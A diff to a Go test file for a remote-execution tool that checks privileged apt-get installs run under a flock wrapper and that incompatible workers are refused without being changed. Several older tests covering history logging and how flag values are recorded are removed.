+		OS:              provision.OSInfo{ID: provision.DebianID},
+		Family:          provision.FamilyDebian,
+		MissingPackages: []string{"cmake"},
+	}
+	if err := provider.Apply(context.Background(), plan, provision.ApplyOptions{}); err != nil {
+		t.Fatalf("Apply: %v", err)
+	}
+	if len(privileged) == 0 {
+		t.Fatal("no command was marked privileged")
+	}
+	for _, cmd := range privileged {
+		if !strings.Contains(cmd, "apt-get") {
+			t.Errorf("privileged command %q is not an apt invocation", cmd)
+		}
+	}
+	for _, cmd := range unprivileged {
+		if strings.Contains(cmd, "sudo") {
+			t.Errorf("unprivileged command %q escalates privilege", cmd)
+		}
+	}
+}
+
+// The serialization boundary itself: privileged commands are wrapped in the
+// worker's own advisory lock, and read-only probes are not, so a diagnostic can
+// never queue behind an unrelated cold install (FR-006, NFR-003).
+func TestLockedRunnerSerializesOnlyPrivilegedCommands(t *testing.T) {
+	t.Parallel()
+
+	var seen [][]string
+	runner := lockedRunner{
+		inner: provision.RunnerFunc(func(_ context.Context, cmd provision.Command) (int, error) {
+			seen = append(seen, cmd.Argv)
+			return 0, nil
+		}),
+		lockPath: "/srv/rexec/locks/cold-install.lock",
+	}
+	if _, err := runner.Run(context.Background(), provision.Command{Argv: []string{"dpkg-query", "-W"}}); err != nil {
+		t.Fatalf("unprivileged run: %v", err)
+	}
+	if _, err := runner.Run(context.Background(), provision.Command{
+		Argv:       []string{"sudo", "apt-get", "install", "-y", "cmake"},
+		Privileged: true,
+	}); err != nil {
+		t.Fatalf("privileged run: %v", err)
+	}
+
+	if strings.Join(seen[0], " ") != "dpkg-query -W" {
+		t.Errorf("unprivileged command = %q, want it unwrapped", seen[0])
+	}
+	want := "flock -- /srv/rexec/locks/cold-install.lock sudo apt-get install -y cmake"
+	if strings.Join(seen[1], " ") != want {
+		t.Errorf("privileged command = %q, want %q", strings.Join(seen[1], " "), want)
+	}
+}
+
+// The baseline and its mise release are operator-owned: an incompatible worker
+// is reported and refused, never "fixed" by a rexec mutation (FR-011, ERR-001).
+func TestABaselineMismatchIsReportedAndNeverMutated(t *testing.T) {
+	for _, tc := range []struct {
+		name       string
+		args       []string
+		wantStatus int
+	}{
+		{name: "doctor", args: []string{"doctor"}, wantStatus: statusClientOrCancelled},
+		{name: "setup", args: []string{"setup"}, wantStatus: statusWorkerUnavailable},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			p := newInproc(t)
+			p.rootConfig(t, "\n[provision.debian]\npackages = [\"cmake\"]\n")
+			w := installFakeWorker(t)
+			workerDirs(t, w)
+			debianWorker(t)
+			w.compatOverrides = map[string]string{"mise_version": "2020.1.1"}
+
+			if code := run(tc.args); code != tc.wantStatus {
+				t.Errorf("exit status = %d, want %d", code, tc.wantStatus)
 			}
-			if !strings.Contains(string(data), "level=DEBUG") {
-				t.Errorf("diagnostics.log = %q, want debug diagnostics for the subcommand", data)
+			commands := p.sshCommands(t)
+			for _, forbidden := range []string{"apt-get", "sudo", "mise", "rm -rf"} {
+				if strings.Contains(commands, forbidden) {
+					t.Errorf("an incompatible baseline was mutated with %q: %s", forbidden, commands)
+				}
+			}
+			if w.coldInstalls() != 0 {
+				t.Errorf("an incompatible baseline performed %d cold installs, want 0", w.coldInstalls())
 			}
 		})
 	}
 }
 
-// A failed management subcommand is recorded with the classification the caller
-// saw, so the log distinguishes "the host was down" from "the command worked".
-func TestManagementSubcommandRecordsFailureKind(t *testing.T) {
-	p := newInproc(t)
-	t.Setenv("REXEC_TEST_SSH_FAIL", "1")
-
-	if code := run([]string{"sync"}); code == 0 {
-		t.Fatal("sync against an unavailable host succeeded")
-	}
-
-	records := readHistory(t, p)
-	if len(records) != 1 {
-		t.Fatalf("history holds %d records, want 1", len(records))
-	}
-	if got := records[0].FailureKind; got != "remote-unavailable" {
-		t.Errorf("failure_kind = %q, want %q", got, "remote-unavailable")
-	}
-}
-
-// A management subcommand's record must not carry flag values: the log lives in
-// a working tree and a forwarded value is the caller's business, not the log's.
-func TestManageArgvCarriesNoFlagValues(t *testing.T) {
+// worker contract sanity: the capacity floor this client enforces is the one
+// the worker protocol publishes, so the two can never drift apart.
+func TestCapacityFloorMatchesTheWorkerContract(t *testing.T) {
 	t.Parallel()
 
-	inv := invocation{
-		sub:    "clean",
-		action: "",
-		opts:   options{cleanAll: true, noWait: true, env: []string{"TOKEN=secret"}},
+	if worker.MinFreeKiB != 5*1024*1024 {
+		t.Errorf("MinFreeKiB = %d, want 5 GiB in KiB", worker.MinFreeKiB)
 	}
-	got := manageArgv(inv)
-	want := []string{"rexec", "clean", "--all", "--no-wait"}
-	if !slices.Equal(got, want) {
-		t.Errorf("manageArgv() = %q, want %q", got, want)
-	}
-}
-
-// holdWorkspaceLock takes the legacy management workspace lock for the rest of
-// the test, so the subcommand under test observes a busy workspace. flock is
-// held per open file description, so a second acquisition from this same
-// process is refused exactly as another process's would be.
-func holdWorkspaceLock(t *testing.T) {
-	t.Helper()
-
-	a := newTestApp(t)
-	path, err := a.lockPath()
-	if err != nil {
-		t.Fatalf("lockPath: %v", err)
-	}
-	held, err := lock.Acquire(context.Background(), path, false)
-	if err != nil {
-		t.Fatalf("acquire workspace lock: %v", err)
-	}
-	t.Cleanup(func() {
-		if err := held.Release(); err != nil {
-			t.Errorf("release workspace lock: %v", err)
-		}
-	})
 }
